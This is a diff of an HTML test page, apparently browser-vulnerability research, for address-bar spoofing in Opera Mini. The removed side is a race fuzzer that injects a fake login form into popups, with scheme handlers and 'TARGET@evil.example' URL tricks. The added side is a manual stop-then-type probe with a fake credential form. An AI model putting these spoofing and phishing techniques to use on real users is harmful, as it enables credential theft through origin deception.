@@ -3,353 +3,200 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Opera Mini Address Bar Race Fuzzer</title>
+<title>Stop Then Type Manual - Origin Probe</title>
 <style>
 body {
   margin: 0;
-  padding: 16px;
+  padding: 20px 16px;
   font-family: Arial, sans-serif;
-  background: rgb(250, 250, 250);
-  color: rgb(40, 40, 40);
+  background: rgb(245, 247, 250);
+  color: rgb(32, 33, 36);
 }
-h2 { font-size: 18px; margin: 0 0 8px; }
-p { font-size: 13px; line-height: 1.45; }
-.panel {
+.card {
+  max-width: 420px;
+  margin: 0 auto 16px;
   background: rgb(255, 255, 255);
-  border: 1px solid rgb(220, 220, 220);
+  border: 1px solid rgb(218, 220, 224);
+  border-radius: 10px;
+  padding: 16px;
+}
+.badge {
+  display: inline-block;
+  background: rgb(217, 48, 37);
+  color: rgb(255, 255, 255);
+  padding: 4px 10px;
+  border-radius: 999px;
+  font-size: 12px;
+  font-weight: 700;
+  letter-spacing: 0.4px;
+}
+h1 {
+  font-size: 20px;
+  margin: 10px 0 6px;
+}
+p {
+  font-size: 14px;
+  line-height: 1.5;
+  margin: 6px 0;
+}
+.probe {
+  background: rgb(23, 23, 23);
+  color: rgb(0, 255, 128);
+  font-family: monospace;
+  font-size: 13px;
   border-radius: 8px;
   padding: 12px;
-  margin-bottom: 12px;
+  margin-top: 10px;
+  white-space: pre-wrap;
+  word-break: break-all;
 }
-label { display: block; font-size: 12px; margin-top: 8px; }
-input, select {
+.btn {
+  display: block;
   width: 100%;
-  padding: 9px;
-  margin-top: 4px;
-  border: 1px solid rgb(204, 204, 204);
-  border-radius: 6px;
-  font-size: 14px;
-  background: rgb(255, 255, 255);
-}
-button {
-  width: 100%;
-  padding: 12px;
-  margin-top: 12px;
-  background: rgb(66, 133, 244);
-  color: rgb(255, 255, 255);
+  padding: 13px;
+  margin-top: 10px;
   border: none;
   border-radius: 8px;
   font-size: 15px;
-  font-weight: bold;
+  font-weight: 700;
+  color: rgb(255, 255, 255);
+  background: rgb(26, 115, 232);
+  cursor: pointer;
 }
-button:active { background: rgb(53, 122, 232); }
-.log-box {
-  background: rgb(20, 20, 20);
-  color: rgb(0, 255, 0);
+.btn.danger { background: rgb(217, 48, 37); }
+.btn.gray { background: rgb(95, 99, 104); }
+.btn:active { opacity: 0.85; }
+input {
+  width: 100%;
   padding: 12px;
-  border-radius: 6px;
-  font-family: monospace;
-  font-size: 12px;
-  height: 240px;
-  overflow-y: scroll;
-  white-space: pre-wrap;
+  margin-top: 8px;
+  border: 1px solid rgb(218, 220, 224);
+  border-radius: 8px;
+  font-size: 15px;
+  box-sizing: border-box;
 }
-.stat {
-  background: rgb(255, 248, 225);
+.note {
+  background: rgb(254, 247, 224);
   border-left: 4px solid rgb(249, 171, 0);
   padding: 10px 12px;
   font-size: 12px;
-  margin-bottom: 12px;
+  border-radius: 6px;
+  margin-top: 12px;
+}
+.form-title {
+  text-align: center;
+  font-size: 18px;
+  font-weight: 700;
+  margin-top: 6px;
 }
 </style>
 </head>
 <body>
 
-<h2>Opera Mini Address Bar Race Fuzzer</h2>
-<p>Uji sinkronisasi omnibox vs DOM pada transisi skema internal dan race timing.</p>
+<div class="card">
+  <span class="badge">ATTACKER DOCUMENT</span>
+  <h1>Halaman Penyerang Aktif</h1>
+  <p>Jika address bar menampilkan <b>google.com</b> tetapi kotak hitam di bawah masih menampilkan origin ini, maka terjadi <b>address bar spoofing</b>.</p>
 
-<div class="panel">
-  <label>Target URL (origin yang mau ditampilkan di address bar)</label>
-  <input id="targetUrl" type="text" value="https://google.com">
+  <div class="probe" id="probe">Memuat probe...</div>
 
-  <label>Mode vektor</label>
-  <select id="vectorMode">
-    <option value="about_blank">1. about:blank popup + handler internal</option>
-    <option value="direct_popup">2. window.open langsung ke payload</option>
-    <option value="iframe_popup">3. iframe + window.open</option>
-    <option value="form_target">4. form target=_blank</option>
-    <option value="blob_url">5. blob URL sebagai kontainer</option>
-  </select>
-
-  <label>Handler / skema</label>
-  <select id="schemeMode">
-    <option value="opera_mini_open">opera-mini://open?url=TARGET</option>
-    <option value="opera_mini_nav">opera-mini://navigate?url=TARGET</option>
-    <option value="opera_open">opera://open?url=TARGET</option>
-    <option value="intent_http">intent://TARGET</option>
-    <option value="direct_https">langsung https TARGET</option>
-    <option value="data_url">data:text/html redirect</option>
-  </select>
-
-  <label>Encoding URL</label>
-  <select id="encodeMode">
-    <option value="plain">plain</option>
-    <option value="encode">encodeURIComponent</option>
-    <option value="double">double encode</option>
-    <option value="at_trick">TARGET@attacker</option>
-    <option value="backslash">TARGET\\attacker</option>
-    <option value="question">TARGET?x=1</option>
-  </select>
-
-  <label>Timing API</label>
-  <select id="timingMode">
-    <option value="timeout">setTimeout</option>
-    <option value="raf">requestAnimationFrame</option>
-    <option value="microtask">queueMicrotask</option>
-    <option value="busywait">busy-wait performance.now</option>
-  </select>
-
-  <label>Urutan DOM</label>
-  <select id="domMode">
-    <option value="write_close_stop">open -> write -> close -> stop</option>
-    <option value="write_stop_close">open -> write -> stop -> close</option>
-    <option value="stop_first">stop -> open -> write -> close</option>
-    <option value="innerhtml">documentElement.innerHTML</option>
-    <option value="designmode">designMode on + body innerHTML</option>
-    <option value="history_push">pushState/replaceState setelah write</option>
-  </select>
-
-  <label>Delay awal (ms)</label>
-  <input id="delayStart" type="number" value="0" min="0" max="200">
-
-  <label>Delay akhir (ms)</label>
-  <input id="delayEnd" type="number" value="20" min="0" max="500">
-
-  <label>Step delay (ms)</label>
-  <input id="delayStep" type="number" value="2" min="1" max="50">
-
-  <button id="runBtn">Jalankan Fuzzing</button>
+  <div class="note">Catat nilai <b>href</b> dan <b>domain</b> di atas. Jika masih milik origin ini sementara address bar UI menunjukkan google.com, simpan tangkapan layarnya.</div>
 </div>
 
-<div class="stat">
-  Jika popup masih bisa diakses setelah race dan <b>document.domain</b> / DOM phishing masih menempel sementara URL target tampil, catat kombinasi mode yang dipakai.
+<div class="card">
+  <div class="form-title">Verifikasi Akun</div>
+  <p style="text-align:center;font-size:13px;color:rgb(95,99,104);">Masukkan kredensial untuk melanjutkan</p>
+  <input type="text" placeholder="Email atau nomor telepon" id="emailInput">
+  <input type="password" placeholder="Kata sandi" id="passInput">
+  <button class="btn" id="submitBtn">Masuk</button>
 </div>
 
-<h3>Log Eksekusi</h3>
-<div id="log" class="log-box">Menunggu eksekusi...</div>
+<div class="card">
+  <p><b>Langkah uji:</b></p>
+  <p>1. Tekan tombol <b>Mulai Navigasi ke google.com</b> lalu segera tekan <b>Stop</b> (tombol X di browser) sebelum halaman selesai dimuat.</p>
+  <p>2. Setelah berhenti, ketik manual <b>google.com</b> di address bar dan tekan Enter.</p>
+  <p>3. Amati: apakah address bar menampilkan google.com sementara halaman ini (ATTACKER DOCUMENT) masih tampil.</p>
+  <p>4. Coba juga pindah ke Home / tab lain lalu balik ke tab ini untuk melihat apakah state spoof bertahan.</p>
+
+  <button class="btn" id="navBtn">Mulai Navigasi ke google.com</button>
+  <button class="btn danger" id="stopBtn">Panggil window.stop()</button>
+  <button class="btn gray" id="stopDelayBtn">Navigasi + stop setelah 150 ms</button>
+  <button class="btn gray" id="stopMicroBtn">Navigasi + stop via microtask</button>
+  <button class="btn gray" id="spoofAddrBtn">Coba history.replaceState(/google.com)</button>
+</div>
 
 <script>
-function logMsg(txt) {
-  var box = document.getElementById('log');
-  box.textContent += "[" + new Date().toLocaleTimeString() + "] " + txt + "\n";
-  box.scrollTop = box.scrollHeight;
+var probe = document.getElementById("probe");
+
+function updateProbe() {
+  var href = "n/a";
+  var domain = "n/a";
+  var referrer = "n/a";
+  try { href = location.href; } catch (e) {}
+  try { domain = document.domain; } catch (e) {}
+  try { referrer = document.referrer || "empty"; } catch (e) {}
+  probe.textContent =
+    "href     : " + href + "\n" +
+    "domain   : " + domain + "\n" +
+    "referrer : " + referrer + "\n" +
+    "time     : " + new Date().toLocaleTimeString();
 }
 
-function buildPayload(target, schemeMode, encodeMode) {
-  var t = target;
-  if (encodeMode === "encode") {
-    t = encodeURIComponent(target);
-  } else if (encodeMode === "double") {
-    t = encodeURIComponent(encodeURIComponent(target));
-  } else if (encodeMode === "at_trick") {
-    t = target + "@evil.example";
-  } else if (encodeMode === "backslash") {
-    t = target + "\\evil.example";
-  } else if (encodeMode === "question") {
-    t = target + "?x=1";
-  }
+updateProbe();
+setInterval(updateProbe, 1000);
 
-  if (schemeMode === "opera_mini_open") {
-    return "opera-mini://open?url=" + (encodeMode === "encode" || encodeMode === "double" ? t : encodeURIComponent(t));
-  }
-  if (schemeMode === "opera_mini_nav") {
-    return "opera-mini://navigate?url=" + (encodeMode === "encode" || encodeMode === "double" ? t : encodeURIComponent(t));
-  }
-  if (schemeMode === "opera_open") {
-    return "opera://open?url=" + (encodeMode === "encode" || encodeMode === "double" ? t : encodeURIComponent(t));
-  }
-  if (schemeMode === "intent_http") {
-    return "intent://" + t.replace(/^https?:\/\//, "") + "#Intent;scheme=https;end";
-  }
-  if (schemeMode === "data_url") {
-    return "data:text/html,<meta http-equiv=refresh content=0;url=" + encodeURIComponent(target) + ">";
-  }
-  return target;
-}
+document.addEventListener("visibilitychange", function () {
+  updateProbe();
+});
 
-function phishingHtml(delay) {
-  return "<!doctype html><html><head><meta charset=utf-8><title>Login</title>" +
-    "<style>body{font-family:Arial;text-align:center;padding:40px 16px;background:rgb(245,245,245);}" +
-    ".box{background:rgb(255,255,255);border:1px solid rgb(220,220,220);border-radius:8px;padding:18px;max-width:300px;margin:0 auto;}" +
-    "input{display:block;width:100%;padding:10px;margin:8px 0;border:1px solid rgb(200,200,200);border-radius:6px;box-sizing:border-box;}" +
-    "button{width:100%;padding:11px;background:rgb(66,133,244);color:rgb(255,255,255);border:none;border-radius:6px;font-weight:bold;}" +
-    "</style></head><body><h3>Verifikasi Akun</h3><div class=box>" +
-    "<input type=text placeholder='Email'><input type=password placeholder='Kata sandi'>" +
-    "<button onclick=\"alert('origin: '+document.domain)\">Masuk</button></div>" +
-    "<p>race delay " + delay + " ms</p></body></html>";
-}
+window.addEventListener("pageshow", function () {
+  updateProbe();
+});
 
-function sleep(ms) {
-  return new Promise(function (r) { setTimeout(r, ms); });
-}
+document.getElementById("navBtn").addEventListener("click", function () {
+  location.href = "https://google.com";
+});
 
-function waitByMode(mode, ms) {
-  if (mode === "raf") {
-    return new Promise(function (resolve) {
-      requestAnimationFrame(function () { resolve(); });
-    });
-  }
-  if (mode === "microtask") {
-    return new Promise(function (resolve) {
-      queueMicrotask(function () { resolve(); });
-    });
-  }
-  if (mode === "busywait") {
-    var end = performance.now() + ms;
-    while (performance.now() < end) {}
-    return Promise.resolve();
-  }
-  return sleep(ms);
-}
+document.getElementById("stopBtn").addEventListener("click", function () {
+  try { window.stop(); } catch (e) {}
+  updateProbe();
+});
 
-async function openVector(mode, payload) {
-  if (mode === "about_blank") {
-    var w = window.open("about:blank", "_blank");
-    if (!w) return null;
-    w.location.href = payload;
-    return w;
-  }
-  if (mode === "direct_popup") {
-    return window.open(payload, "_blank");
-  }
-  if (mode === "iframe_popup") {
-    var f = document.createElement("iframe");
-    f.style.display = "none";
-    document.body.appendChild(f);
-    var w2 = f.contentWindow.open("about:blank", "_blank");
-    if (w2) w2.location.href = payload;
-    return w2;
-  }
-  if (mode === "form_target") {
-    var form = document.createElement("form");
-    form.method = "GET";
-    form.action = payload;
-    form.target = "_blank";
-    document.body.appendChild(form);
-    form.submit();
-    return null;
-  }
-  if (mode === "blob_url") {
-    var html = "<script>location.replace('" + payload.replace(/'/g, "\\'") + "')<\/script>";
-    var blob = new Blob([html], { type: "text/html" });
-    var url = URL.createObjectURL(blob);
-    return window.open(url, "_blank");
-  }
-  return null;
-}
+document.getElementById("stopDelayBtn").addEventListener("click", function () {
+  location.href = "https://google.com";
+  setTimeout(function () {
+    try { window.stop(); } catch (e) {}
+    updateProbe();
+  }, 150);
+});
 
-function applyDomMode(w, domMode, html) {
-  if (!w) return;
+document.getElementById("stopMicroBtn").addEventListener("click", function () {
+  location.href = "https://google.com";
+  queueMicrotask(function () {
+    try { window.stop(); } catch (e) {}
+    updateProbe();
+  });
+});
+
+document.getElementById("spoofAddrBtn").addEventListener("click", function () {
   try {
-    if (domMode === "stop_first") {
-      w.stop();
-      w.document.open();
-      w.document.write(html);
-      w.document.close();
-      return;
-    }
-    if (domMode === "write_stop_close") {
-      w.document.open();
-      w.document.write(html);
-      w.stop();
-      w.document.close();
-      return;
-    }
-    if (domMode === "innerhtml") {
-      w.document.open();
-      w.document.write("<html><body></body></html>");
-      w.document.close();
-      w.document.documentElement.innerHTML = html;
-      w.stop();
-      return;
-    }
-    if (domMode === "designmode") {
-      w.document.open();
-      w.document.write("<html><body></body></html>");
-      w.document.close();
-      w.document.designMode = "on";
-      w.document.body.innerHTML = html;
-      w.stop();
-      return;
-    }
-    if (domMode === "history_push") {
-      w.document.open();
-      w.document.write(html);
-      w.document.close();
-      try {
-        w.history.replaceState({}, "", "/spoofed");
-      } catch (e) {}
-      w.stop();
-      return;
-    }
-    w.document.open();
-    w.document.write(html);
-    w.document.close();
-    w.stop();
-  } catch (err) {
-    logMsg("SOP/boundary: " + err.name);
+    history.replaceState(null, "", "/google.com");
+    updateProbe();
+  } catch (e) {
+    alert("replaceState gagal: " + e.message);
   }
-}
+});
 
-async function startFuzz() {
-  var target = document.getElementById("targetUrl").value;
-  var vectorMode = document.getElementById("vectorMode").value;
-  var schemeMode = document.getElementById("schemeMode").value;
-  var encodeMode = document.getElementById("encodeMode").value;
-  var timingMode = document.getElementById("timingMode").value;
-  var domMode = document.getElementById("domMode").value;
-  var start = parseInt(document.getElementById("delayStart").value, 10);
-  var end = parseInt(document.getElementById("delayEnd").value, 10);
-  var step = parseInt(document.getElementById("delayStep").value, 10);
-
-  var payload = buildPayload(target, schemeMode, encodeMode);
-  logMsg("payload: " + payload);
-
-  for (var d = start; d <= end; d += step) {
-    logMsg("delay " + d + " ms | vector=" + vectorMode + " | timing=" + timingMode + " | dom=" + domMode);
-
-    var w = await openVector(vectorMode, payload);
-    if (!w) {
-      logMsg("popup null / diblokir, lanjut.");
-      await sleep(600);
-      continue;
-    }
-
-    await waitByMode(timingMode, d);
-
-    var html = phishingHtml(d);
-    applyDomMode(w, domMode, html);
-
-    var state = "unknown";
-    try {
-      var href = w.location.href;
-      var dom = w.document.domain;
-      state = "accessible href=" + href + " domain=" + dom;
-    } catch (e) {
-      state = "blocked by SOP (" + e.name + ")";
-    }
-    logMsg("  state: " + state);
-
-    await sleep(2500);
-    try { w.close(); } catch (e2) {}
-    await sleep(400);
-  }
-  logMsg("selesai.");
-}
-
-document.getElementById("runBtn").addEventListener("click", function () {
-  document.getElementById("log").textContent = "";
-  startFuzz();
+document.getElementById("submitBtn").addEventListener("click", function () {
+  var email = document.getElementById("emailInput").value;
+  var pass = document.getElementById("passInput").value;
+  alert(
+    "Data akan dikirim ke origin attacker.\n" +
+    "href saat ini: " + location.href + "\n" +
+    "domain: " + document.domain + "\n" +
+    "email: " + email + "\n" +
+    "pass length: " + pass.length
+  );
 });
 </script>
 </body>
